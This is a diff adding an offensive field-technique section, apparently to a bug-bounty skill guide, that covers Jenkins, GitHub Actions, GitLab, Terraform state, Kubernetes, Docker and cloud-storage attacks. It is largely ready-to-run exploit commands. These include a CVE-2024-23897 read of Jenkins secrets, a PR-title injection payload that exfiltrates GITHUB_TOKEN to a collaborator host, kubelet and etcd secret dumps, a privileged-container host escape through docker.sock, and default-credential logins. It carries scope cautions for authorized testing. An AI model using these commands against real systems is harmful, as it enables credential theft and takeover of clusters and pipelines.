@@ -532,3 +532,317 @@ Cross-reference: `hunt-cloud-misconfig` → `CloudWatch RUM weaponization` cover
 - **`m365-entra-attack`** — Azure Managed Identity overlaps Entra service principals. Chain primitive: SSRF on Azure App Service → Managed Identity token → `m365-entra-attack` Graph API enumeration → cross-tenant escalation.
 - **`security-arsenal`** — Load the Cloud IAM Privilege-Escalation Payload Pack (24+ AWS, 8+ Azure, 6+ GCP escalation patterns with `aws cli` one-liners).
 - **`triage-validation`** — Apply the Server-State-vs-Policy gate: a permissive IAM policy alone is not a finding; demonstrate actual privileged action (e.g., read prod secret, create cross-account role) before reporting.
+
+---
+
+## Field techniques (bb context)
+
+> Sources: recon-skills (MIT) — hunt-cicd, hunt-k8s, cloud-iam-deep.
+
+### CI/CD
+
+**Jenkins — detection and CVE-2024-23897 (pre-auth file read, Jenkins ≤ 2.441 / LTS ≤ 2.426.2)**
+
+```bash
+# Fingerprint version — drives CVE selection
+curl -sI "https://$TARGET/" | grep -iE "x-jenkins|x-hudson"
+
+# CVE-2024-23897: args4j @-prefixed CLI argument expansion lets unauthenticated callers
+# read arbitrary server files. Read secret.key + credentials.xml → decrypt stored creds → admin → RCE.
+curl -s "https://$TARGET/jnlpJars/jenkins-cli.jar" -o /tmp/jenkins-cli.jar
+java -jar /tmp/jenkins-cli.jar -s "https://$TARGET" help "@/var/jenkins_home/secrets/secret.key" 2>&1 | head
+java -jar /tmp/jenkins-cli.jar -s "https://$TARGET" help "@/var/jenkins_home/credentials.xml" 2>&1 | head
+
+# Unauthenticated script console: POST must return id output to be real (403 / login HTML = not a finding)
+curl -s -X POST "https://$TARGET/scriptText" \
+  --data-urlencode 'script=println "id".execute().text'
+```
+
+If anon script console is confirmed, dump the credential store via the Groovy `CredentialsProvider.lookupCredentials(...)` API — it decrypts secrets the UI masks.
+
+**GitHub Actions — `pull_request_target` Pwnrequest + `${{ }}` injection**
+
+```bash
+# Audit target org for vulnerable workflows (pull_request_target / workflow_run + ${{ }} in run:)
+gh search code --owner "$ORG" "pull_request_target" --extension yml --limit 50
+gh search code --owner "$ORG" "workflow_run" --extension yml --limit 50
+# Static analysis: zizmor flags template-injection and dangerous-checkout patterns
+# pip install zizmor && zizmor .github/workflows/
+```
+
+Vulnerable pattern: `pull_request_target` trigger + `actions/checkout` of `head.sha` + `${{ github.event.pull_request.title }}` (or branch/body/label) inside a shell `run:` step. The `${{ }}` expression is substituted *before* the shell runs. Exfiltrate with `printenv GITHUB_TOKEN`, not `cat $VAR`.
+
+```
+# PR title injection payload (breaks out of a shell echo):
+a"; printenv GITHUB_TOKEN | base64 | tr -d '\n' | { read T; curl "https://x.COLLAB/?t=$T"; }; echo "
+```
+
+**GitHub Actions — OIDC trust-policy abuse**
+
+```bash
+# Check IAM roles with a github.com OIDC principal for over-broad sub conditions
+aws iam get-role --role-name "$ROLE_NAME" --query 'Role.AssumeRolePolicyDocument'
+# Red flag: StringLike on sub with "repo:ORG/*:*" or no sub condition (only aud checked).
+# Any workflow in the org (including a fork PR on a misconfigured trigger) can then AssumeRole.
+# Prove: from a workflow you control in-org, assume the role and run aws sts get-caller-identity.
+```
+
+**Self-hosted runner poisoning**
+
+A non-ephemeral runner on a public repo executes fork PR builds — attacker code runs on the runner host. Confirm non-ephemeral by checking `runs-on: self-hosted` labels in workflows and whether the repo is public with PRs allowed. Impact: runner host compromise + IMDS credentials from the runner's cloud instance.
+
+**GitLab CI — runner registration token**
+
+```bash
+curl -s "https://$TARGET/api/v4/projects/$PID/variables" -H "PRIVATE-TOKEN: $TOK"
+curl -s "https://$TARGET/api/v4/runners?type=instance_type" -H "PRIVATE-TOKEN: $TOK"
+# Registration token alone is NOT a finding: prove by registering an ephemeral runner you own
+# that picks up a job and captures its masked variables.
+```
+
+**Terraform state file leakage**
+
+```bash
+for U in \
+  "https://${ORG}.s3.amazonaws.com/terraform.tfstate" \
+  "https://s3.amazonaws.com/${ORG}-tfstate/terraform.tfstate" \
+  "https://storage.googleapis.com/${ORG}-tfstate/default.tfstate" \
+  "https://${ORG}.blob.core.windows.net/tfstate/terraform.tfstate"; do
+  CODE=$(curl -s -o /tmp/tf.json -w "%{http_code}" "$U")
+  [ "$CODE" = "200" ] && echo "[+] $U" && \
+    jq -r '.resources[].instances[].attributes
+            | to_entries[] | select(.key|test("password|secret|private_key|token|access_key";"i"))
+            | "\(.key) = \(.value)"' /tmp/tf.json 2>/dev/null
+done
+# False-positive filter: a state file with only id/arn/tags is NOT a credential leak.
+# Prove impact by using the credential read-only (aws sts get-caller-identity, DB banner).
+```
+
+---
+
+### Kubernetes
+
+*Supplements the existing K8s SA-token / privesc section — operational detail for surfaces not covered above.*
+
+**API anonymous access — correct probe sequence**
+
+```bash
+SRV="https://$TARGET:6443"
+
+# Who am I? (anonymous → "system:anonymous")
+curl -sk "$SRV/apis/authentication.k8s.io/v1/selfsubjectreviews" -X POST \
+  -H 'Content-Type: application/json' \
+  -d '{"apiVersion":"authentication.k8s.io/v1","kind":"SelfSubjectReview"}'
+
+# What can I actually do? (the only honest privilege check — SelfSubjectRulesReview)
+curl -sk "$SRV/apis/authorization.k8s.io/v1/selfsubjectrulesreviews" -X POST \
+  -H 'Content-Type: application/json' \
+  -d '{"kind":"SelfSubjectRulesReview","apiVersion":"authorization.k8s.io/v1","spec":{"namespace":"default"}}'
+
+# Only after access review confirms a privileged verb — read a real Secret to prove impact:
+curl -sk "$SRV/api/v1/secrets" \
+  | python3 -c 'import sys,json;d=json.load(sys.stdin);print(len(d.get("items",[])),"secrets")'
+```
+
+**CVE-2018-1002105** (≤ v1.10.10 / 1.11.4 / 1.12.2): API-server proxy upgrade flaw — unauthenticated or low-priv user escalates to backend (kubelet / aggregated-API) requests with API-server identity → cluster-admin. Fingerprint via `curl -sk "$SRV/version" | jq .gitVersion`.
+
+**Kubelet port 10250 — `/run` (simple output) vs `/exec` (SPDY stream)**
+
+```bash
+# /run returns command output DIRECTLY — use this first:
+curl -sk "https://$TARGET:10250/pods" | python3 -m json.tool 2>/dev/null \
+  | grep -E '"namespace"|"name"' | head -20
+curl -sk -X POST "https://$TARGET:10250/run/$NS/$POD/$CTR" -d "cmd=id"
+curl -sk -X POST "https://$TARGET:10250/run/$NS/$POD/$CTR" \
+  -d "cmd=cat /var/run/secrets/kubernetes.io/serviceaccount/token"
+
+# /exec is a SPDY/WebSocket stream — plain POST returns 302 (not output). Use kubeletctl:
+# kubeletctl --server $TARGET exec "id" -p $POD -c $CTR -n $NS
+# kubeletctl --server $TARGET scan rce      # finds every exec-able pod
+
+# Read-only port 10255 — info disclosure only (pod list, metrics), NOT exec/run:
+curl -s "http://$TARGET:10255/pods" | python3 -m json.tool 2>/dev/null | head
+```
+
+**CVE-2020-8558** (host-network trust): kube-proxy on affected versions makes localhost-only services (kubelet, etcd) reachable via the node IP from adjacent pods — bypasses the loopback trust boundary.
+
+**API-server-mediated kubelet RCE (`nodes/proxy` verb)**
+
+```bash
+# If RBAC grants nodes/proxy, reach kubelet /run through the API server with your token:
+curl -sk "https://$TARGET:6443/api/v1/nodes/$NODE/proxy/run/$NS/$POD/$CTR" \
+  -X POST -d "cmd=id" -H "Authorization: Bearer $TOKEN"
+# This avoids port 10250 entirely and is the primary 2024-2026 post-foothold vector.
+```
+
+**etcd port 2379 — unauthenticated Secret dump**
+
+```bash
+# etcd holds ALL cluster state; Secrets are plaintext unless EncryptionConfiguration is set.
+ETCDCTL_API=3 etcdctl --endpoints="http://$TARGET:2379" get / --prefix --keys-only 2>/dev/null | head -50
+ETCDCTL_API=3 etcdctl --endpoints="http://$TARGET:2379" \
+  get /registry/secrets --prefix 2>/dev/null \
+  | strings | grep -Ei 'token|password|tls.key|dockerconfig' | head -40
+
+# HTTP/JSON gateway probe (key base64: "L3JlZ2lzdHJ5L3NlY3JldHM=" == "/registry/secrets"):
+curl -s "http://$TARGET:2379/v3/kv/range" -H 'Content-Type: application/json' \
+  -d '{"key":"L3JlZ2lzdHJ5L3NlY3JldHM=","range_end":"L3JlZ2lzdHJ5L3NlY3JldHQ=","limit":20}' \
+  | python3 -m json.tool
+
+# Recovered SA token from etcd: replay against the API server with SelfSubjectRulesReview.
+# False positive: 200 from peer port 2380 or a TLS handshake error is NOT unauth client access.
+```
+
+**docker.sock exposure → host escape**
+
+```bash
+# If SSRF/LFI/RCE reaches /var/run/docker.sock:
+curl -s --unix-socket /var/run/docker.sock http://localhost/v1.41/containers/json
+
+# Privileged container bind-mounting host root → read host filesystem (proof of escape):
+```
+
+> **⚠ Caution — resource-creating:** `containers/create` + `start` writes a new privileged container to the target host (mounts host `/`). Run ONLY with explicit written scope approval. Remove the artifact immediately after proof: `curl --unix-socket /var/run/docker.sock -X DELETE "http://localhost/v1.41/containers/poc?force=1"`.
+
+```bash
+curl -s --unix-socket /var/run/docker.sock -H 'Content-Type: application/json' \
+  -X POST "http://localhost/v1.41/containers/create?name=poc" \
+  -d '{"Image":"alpine","Cmd":["cat","/host/etc/hostname"],
+       "HostConfig":{"Binds":["/:/host"],"Privileged":true}}'
+curl -s --unix-socket /var/run/docker.sock -X POST http://localhost/v1.41/containers/poc/start
+curl -s --unix-socket /var/run/docker.sock "http://localhost/v1.41/containers/poc/logs?stdout=1"
+# Proof: /host/etc/hostname must differ from the container's hostname.
+```
+
+Container-escape CVEs — gate on confirmed runc version before claiming:
+- **CVE-2024-21626 "Leaky Vessels" (runc ≤ 1.1.11):** `WORKDIR` pointing at a leaked `/proc/self/fd/<n>` host FD → host filesystem escape from a malicious image or `runc exec`.
+- **CVE-2019-5736:** overwrite `/proc/self/exe` from inside a container → host root on next runc invocation.
+
+**EphemeralContainers node-shell (post-token)**
+
+> **⚠ Caution — irreversible workload mutation:** This PATCH permanently modifies a running production pod (ephemeral containers cannot be removed until pod restart) and can affect scheduling/restart behavior. Run ONLY under explicit written scope approval.
+
+```bash
+# With pods/ephemeralcontainers RBAC verb:
+kubectl debug "node/$NODE" -it --image=busybox    # mounts host root at /host → chroot /host
+# Or via API:
+curl -sk -X PATCH "$API/api/v1/namespaces/$NS/pods/$POD/ephemeralcontainers" \
+  -H "Authorization: Bearer $TOKEN" -H 'Content-Type: application/strategic-merge-patch+json' \
+  -d '{"spec":{"ephemeralContainers":[{"name":"x","image":"busybox",
+       "command":["sleep","1d"],"securityContext":{"privileged":true}}]}}'
+```
+
+**K8s Dashboard (port 8443) + Helm/Tiller remnants (port 44134)**
+
+```bash
+# Dashboard skip-login / token-less API (200 + real items = unauth data access):
+curl -sk "https://$TARGET:8443/api/v1/secret/default"
+curl -sk "https://$TARGET:8443/api/v1/namespace"
+
+# Helm 2 Tiller remnant — gRPC on 44134, historically no auth → installs as Tiller's SA (often cluster-admin):
+nmap -p 44134 -sV "$TARGET"
+# helm --host $TARGET:44134 ls
+```
+
+**Bound / projected SA token — decode audience before claiming API impact**
+
+```bash
+# Modern tokens are audience-bound and rotate ~1h. Decode before asserting K8s API reuse:
+echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | python3 -m json.tool
+# Check: "aud" (must match api-server audience to authenticate), "exp" (may already be expired).
+# If aud is ["vault"] or a cloud service, the token will NOT authenticate to the K8s API.
+```
+
+---
+
+### Cloud IAM (AWS / GCP / Azure)
+
+*Supplements existing IAM enumeration and privesc sections — additional serverless, storage, and self-hosted patterns.*
+
+**GCP Cloud Functions — unauthenticated HTTP probe**
+
+```bash
+# URL pattern: https://{REGION}-{PROJECT_ID}.cloudfunctions.net/{FUNCTION_NAME}
+# Discover PROJECT_ID from JS bundles, API error bodies, or gcf-sources-* bucket names.
+
+# Test all HTTP methods without auth (200/201/204 on DELETE/PUT/POST = critical):
+```
+
+> **⚠ Note:** POST/PUT/DELETE invoke the function's business logic and may mutate or delete data. Verify the function's documented interface before sending mutating verbs; prefer GET/OPTIONS for blind probing.
+
+```bash
+for METHOD in GET POST PUT DELETE; do
+  CODE=$(curl -s -o /tmp/cf_out -w "%{http_code}" -X "$METHOD" \
+    -H 'Content-Type: application/json' -d '{"test":"test"}' \
+    "https://us-central1-${PROJECT_ID}.cloudfunctions.net/${FUNC}")
+  echo "$METHOD -> $CODE"
+  [ "$CODE" != "401" ] && [ "$CODE" != "403" ] && [ "$CODE" != "404" ] && [ "$CODE" != "405" ] \
+    && echo "[!] ACCEPTED" && head -5 /tmp/cf_out
+done
+
+# Source-code bucket (gcf-sources-* pattern) — often public-readable:
+curl -s "https://storage.googleapis.com/storage/v1/b?project=${PROJECT_ID}&prefix=gcf-sources" \
+  -H "Authorization: Bearer $TOKEN"
+# 200 with bucket items → pull source archives → inspect for embedded creds.
+```
+
+**Firebase open sign-up + Firestore public read**
+
+```bash
+# Anonymous auth enabled (any caller gets an idToken → access Firebase/Firestore):
+curl -s -X POST \
+  "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=${FIREBASE_API_KEY}" \
+  -H 'Content-Type: application/json' -d '{"returnSecureToken":true}'
+# 200 + idToken = anonymous sign-in enabled; use token to enumerate RTDB / Firestore.
+
+# Firestore public read (no auth needed):
+curl -s "https://firestore.googleapis.com/v1/projects/${PROJECT_ID}/databases/(default)/documents"
+# 200 with document data = unauthenticated read; 403 = properly restricted.
+```
+
+**GCP Artifact Registry — unauthenticated image pull**
+
+```bash
+# Pull without credentials to confirm public image registry:
+crane ls "gcr.io/${PROJECT_ID}/${IMAGE}" 2>/dev/null
+docker pull "gcr.io/${PROJECT_ID}/${IMAGE}" 2>/dev/null
+# If successful: inspect layers for embedded secrets.
+docker save "gcr.io/${PROJECT_ID}/${IMAGE}" | tar x -C /tmp/img_layers/
+grep -rE 'key|secret|password|token' /tmp/img_layers/ 2>/dev/null | head -20
+```
+
+**S3 bucket upload test — common-name pattern sweep**
+
+```bash
+# The existing skill covers listing; this supplements with write-access confirmation:
+for B in "${ORG}" "${ORG}-prod" "${ORG}-dev" "${ORG}-uploads" \
+          "${ORG}-media" "${ORG}-backup" "${ORG}-static" "static.${ORG}.com"; do
+  CODE=$(curl -sk -o /dev/null -w "%{http_code}" "https://${B}.s3.amazonaws.com/")
+  [ "$CODE" != "404" ] && echo "$B -> HTTP $CODE"
+done
+# If bucket lists objects: confirm write access with a non-destructive PUT (new unique key, do not overwrite).
+```
+
+**MinIO — default credentials + admin API**
+
+```bash
+# Health check (no auth required on open instances):
+curl -sI "http://$TARGET:9000/minio/health/live"
+# Admin info endpoint:
+curl -s "http://$TARGET:9000/minio/admin/v3/info"
+# Web console default creds (port 9001):
+curl -s -X POST "http://$TARGET:9001/api/v1/login" \
+  -H 'Content-Type: application/json' \
+  -d '{"accessKey":"minioadmin","secretKey":"minioadmin"}'
+# S3-compatible object list:
+curl -s "http://$TARGET:9000/${BUCKET}?list-type=2"
+```
+
+**Azure Blob Storage — anonymous container enumeration**
+
+```bash
+# Public-access containers (anonymous read tier):
+curl -s "https://${ACCOUNT}.blob.core.windows.net/${CONTAINER}?restype=container&comp=list" | head -30
+# 200 with XML blob list = anonymous read confirmed.
+# Check for sensitive file patterns (.env, *.key, *.pem, backup.sql) in the listing.
+```
